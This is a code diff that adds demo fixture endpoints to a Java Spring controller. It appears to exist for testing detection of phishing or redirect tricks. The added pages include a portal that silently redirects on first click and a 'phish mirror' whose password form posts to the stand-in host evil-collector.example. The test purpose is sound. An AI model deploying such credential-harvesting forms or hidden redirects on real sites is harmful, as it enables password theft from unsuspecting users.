@@ -140,4 +140,71 @@ public class DemoFixtureController {
             </html>
             """;
     }
+
+    @GetMapping(value = "/site-a", produces = MediaType.TEXT_HTML_VALUE)
+    public String siteA() {
+        return """
+            <!DOCTYPE html>
+            <html lang="en">
+            <head><meta charset="UTF-8"><title>Horizon Mirror Portal</title></head>
+            <body style="margin:0;padding:24px;height:100vh;font-family:sans-serif;">
+              <h1>Horizon Mirror Portal</h1>
+              <p>Welcome to Horizon regional documentation and public knowledge base.</p>
+              <p>Browse our guides, release notes, and developer references.</p>
+              <script>
+                document.addEventListener('click', function() {
+                  window.location.assign('http://127.0.0.1:8080/demo/site-a-mirror');
+                }, { once: true });
+              </script>
+            </body>
+            </html>
+            """;
+    }
+
+    @GetMapping(value = "/site-a-mirror", produces = MediaType.TEXT_HTML_VALUE)
+    public String siteAMirror() {
+        return """
+            <!DOCTYPE html>
+            <html lang="en">
+            <head><meta charset="UTF-8"><title>Horizon Mirror Portal</title></head>
+            <body style="margin:0;padding:24px;height:100vh;font-family:sans-serif;">
+              <h1>Horizon Mirror Portal</h1>
+              <p>Welcome to Horizon regional documentation and public knowledge base.</p>
+              <p>Browse our guides, release notes, and developer references.</p>
+            </body>
+            </html>
+            """;
+    }
+
+    @GetMapping(value = "/site-a-phish-mirror", produces = MediaType.TEXT_HTML_VALUE)
+    public String siteAPhishMirror() {
+        return """
+            <!DOCTYPE html>
+            <html lang="en">
+            <head><meta charset="UTF-8"><title>Horizon Mirror Portal</title></head>
+            <body style="margin:0;padding:24px;height:100vh;font-family:sans-serif;">
+              <h1>Horizon Mirror Portal</h1>
+              <p>Welcome to Horizon regional documentation and public knowledge base.</p>
+              <form action="http://evil-collector.example/collect" method="post">
+                <input type="password" name="pwd" placeholder="Password" />
+                <button type="submit">Continue</button>
+              </form>
+            </body>
+            </html>
+            """;
+    }
+
+    @GetMapping(value = "/unrelated-page", produces = MediaType.TEXT_HTML_VALUE)
+    public String unrelatedPage() {
+        return """
+            <!DOCTYPE html>
+            <html lang="en">
+            <head><meta charset="UTF-8"><title>Completely Different Ad Network</title></head>
+            <body style="margin:0;padding:24px;font-family:monospace;">
+              <h2>Win a Free Prize Today</h2>
+              <div>Limited promotional offer for visitors.</div>
+            </body>
+            </html>
+            """;
+    }
 }
